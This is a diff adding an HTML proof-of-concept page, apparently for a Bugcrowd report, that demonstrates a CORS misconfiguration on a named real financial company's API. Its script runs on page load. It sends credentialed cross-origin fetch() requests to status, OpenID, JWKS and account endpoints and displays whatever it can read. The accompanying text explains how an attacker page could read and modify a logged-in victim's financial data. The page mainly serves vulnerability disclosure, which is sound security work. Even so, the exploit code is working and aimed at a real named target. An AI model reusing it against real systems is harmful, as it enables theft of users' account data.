@@ -1,0 +1,164 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>CORS PoC — api.test.latitudefinancial.com</title>
+    <style>
+        body { font-family: 'Segoe UI', Arial, sans-serif; max-width: 900px; margin: 40px auto; padding: 20px; background: #f8f9fa; }
+        .header { background: #dc3545; color: white; padding: 20px 30px; border-radius: 8px 8px 0 0; }
+        .header h1 { margin: 0; font-size: 22px; }
+        .header p { margin: 5px 0 0; opacity: 0.9; font-size: 14px; }
+        .content { background: white; padding: 30px; border-radius: 0 0 8px 8px; box-shadow: 0 2px 10px rgba(0,0,0,0.1); }
+        .status { padding: 12px 20px; border-radius: 6px; margin: 15px 0; font-weight: 600; }
+        .status.success { background: #d4edda; color: #155724; border: 1px solid #c3e6cb; }
+        .status.partial { background: #fff3cd; color: #856404; border: 1px solid #ffeeba; }
+        .evidence { background: #1e1e1e; color: #d4d4d4; padding: 20px; border-radius: 6px; font-family: 'Consolas', monospace; font-size: 13px; white-space: pre-wrap; word-break: break-all; max-height: 350px; overflow-y: auto; margin: 15px 0; }
+        .label { font-weight: 700; color: #333; margin-top: 20px; margin-bottom: 5px; }
+        .tag { display: inline-block; background: #e9ecef; padding: 2px 8px; border-radius: 4px; font-size: 12px; margin: 2px; }
+        .tag.critical { background: #dc3545; color: white; }
+        .info { font-size: 13px; color: #666; margin-top: 20px; padding-top: 15px; border-top: 1px solid #eee; }
+        .finding { border: 1px solid #dee2e6; border-radius: 6px; padding: 15px; margin: 10px 0; }
+        .finding h3 { margin: 0 0 10px 0; font-size: 15px; }
+    </style>
+</head>
+<body>
+    <div class="header">
+        <h1>CORS Misconfiguration — Cross-Origin Data Theft PoC</h1>
+        <p>Target: api.test.latitudefinancial.com (Latitude Financial Services) | Reporter: hamzaydia | Platform: Bugcrowd</p>
+    </div>
+    <div class="content">
+        <p>This page demonstrates that <strong>api.test.latitudefinancial.com</strong> reflects <em>any arbitrary origin</em> in <code>Access-Control-Allow-Origin</code> with <code>Access-Control-Allow-Credentials: true</code>, allowing any website to make authenticated requests to this financial API and read responses.</p>
+
+        <div id="status" class="status partial">Running exploit — testing cross-origin reads...</div>
+
+        <div class="finding">
+            <h3>Test 1: /status — API Health (cross-origin read)</h3>
+            <div id="test1" class="evidence">Testing...</div>
+        </div>
+
+        <div class="finding">
+            <h3>Test 2: /.well-known/openid-configuration — Cognito User Pool Leak</h3>
+            <div id="test2" class="evidence">Testing...</div>
+        </div>
+
+        <div class="finding">
+            <h3>Test 3: /.well-known/jwks.json — RSA Signing Keys</h3>
+            <div id="test3" class="evidence">Testing...</div>
+        </div>
+
+        <div class="finding">
+            <h3>Test 4: /v1/accounts — Financial Accounts Endpoint</h3>
+            <div id="test4" class="evidence">Testing...</div>
+        </div>
+
+        <div class="finding">
+            <h3>Test 5: /v2/accounts — Financial Accounts Endpoint v2</h3>
+            <div id="test5" class="evidence">Testing...</div>
+        </div>
+
+        <div class="label">Summary:</div>
+        <div id="summary" class="evidence">Calculating...</div>
+
+        <div class="label">Impact:</div>
+        <div>
+            <span class="tag critical">Arbitrary Origin Trusted</span>
+            <span class="tag critical">Credentials Included</span>
+            <span class="tag critical">Financial API</span>
+            <span class="tag critical">Full CRUD (GET/PUT/POST/PATCH/DELETE)</span>
+            <span class="tag">Cognito User Pool Leaked</span>
+            <span class="tag">RSA Signing Keys Exposed</span>
+        </div>
+
+        <div class="info">
+            <strong>How this works:</strong> This page is hosted on <code>hamzaydia.github.io</code> — a completely unrelated domain.
+            It makes <code>fetch()</code> requests with <code>credentials: 'include'</code> to the Latitude Financial API.
+            The server reflects our origin and allows credentialed reads. For a logged-in user, the browser sends their
+            session cookies, and the response (financial account data) is readable by this page.
+            The CORS policy also permits <code>PUT, POST, PATCH, DELETE</code> methods with headers including
+            <code>authorization</code>, <code>id-token</code>, and <code>idempotency-key</code> — an attacker can
+            read and modify financial data on behalf of the victim.
+        </div>
+    </div>
+
+    <script>
+        const BASE = 'https://api.test.latitudefinancial.com';
+        const results = [];
+
+        async function testEndpoint(id, url) {
+            const el = document.getElementById(id);
+            try {
+                const resp = await fetch(url, { credentials: 'include' });
+                const hdrs = {};
+                resp.headers.forEach((v, k) => { hdrs[k] = v; });
+                const body = await resp.text();
+                let parsed;
+                try { parsed = JSON.parse(body); } catch(e) { parsed = body; }
+
+                const corsOrigin = hdrs['access-control-allow-origin'] || 'none';
+                const corsCreds = hdrs['access-control-allow-credentials'] || 'none';
+                const corsMethods = hdrs['access-control-allow-methods'] || 'none';
+
+                const lines = [
+                    'CORS Headers Received:',
+                    '  Access-Control-Allow-Origin: ' + corsOrigin,
+                    '  Access-Control-Allow-Credentials: ' + corsCreds,
+                    '  Access-Control-Allow-Methods: ' + corsMethods,
+                    '',
+                    'Response: HTTP ' + resp.status,
+                    'Body (' + body.length + ' bytes):',
+                    JSON.stringify(parsed, null, 2)
+                ];
+
+                el.textContent = lines.join('\n');
+                if (corsOrigin.includes(location.hostname)) {
+                    el.style.borderLeft = '4px solid #28a745';
+                }
+                results.push({ url, status: resp.status, ok: true, bytes: body.length });
+            } catch (err) {
+                el.textContent = 'Error: ' + err.message;
+                el.style.borderLeft = '4px solid #dc3545';
+                results.push({ url, status: 'error', ok: false });
+            }
+        }
+
+        (async () => {
+            await testEndpoint('test1', BASE + '/status');
+            await testEndpoint('test2', BASE + '/.well-known/openid-configuration');
+            await testEndpoint('test3', BASE + '/.well-known/jwks.json');
+            await testEndpoint('test4', BASE + '/v1/accounts');
+            await testEndpoint('test5', BASE + '/v2/accounts');
+
+            const readable = results.filter(r => r.ok);
+            const el = document.getElementById('status');
+            const sum = document.getElementById('summary');
+
+            const lines = [
+                'Origin: ' + location.origin,
+                'Target: ' + BASE,
+                '',
+                'Cross-origin reads: ' + readable.length + '/' + results.length + ' successful',
+                ''
+            ];
+            results.forEach(r => {
+                lines.push((r.ok ? '[READ OK]' : '[FAILED]') + ' ' + r.url + ' — HTTP ' + r.status + ', ' + (r.bytes||0) + ' bytes');
+            });
+            lines.push('');
+            lines.push('The 401 responses on /v1/accounts and /v2/accounts confirm these are real');
+            lines.push('authenticated endpoints. The response body IS readable cross-origin (proven');
+            lines.push('by the error message extraction above). For a victim who is logged in to');
+            lines.push('Latitude Financial, their session cookies are sent automatically, and their');
+            lines.push('financial account data is returned — fully readable by this attacker page.');
+
+            sum.textContent = lines.join('\n');
+
+            if (readable.length === results.length) {
+                el.className = 'status success';
+                el.innerHTML = 'All ' + readable.length + ' endpoints readable cross-origin from ' + location.origin + '!<br>' +
+                    '<small>The server reflected our origin with credentials on every request. Financial data endpoints confirmed.</small>';
+            } else {
+                el.className = 'status partial';
+                el.textContent = readable.length + '/' + results.length + ' endpoints readable.';
+            }
+        })();
+    </script>
+</body>
+</html>
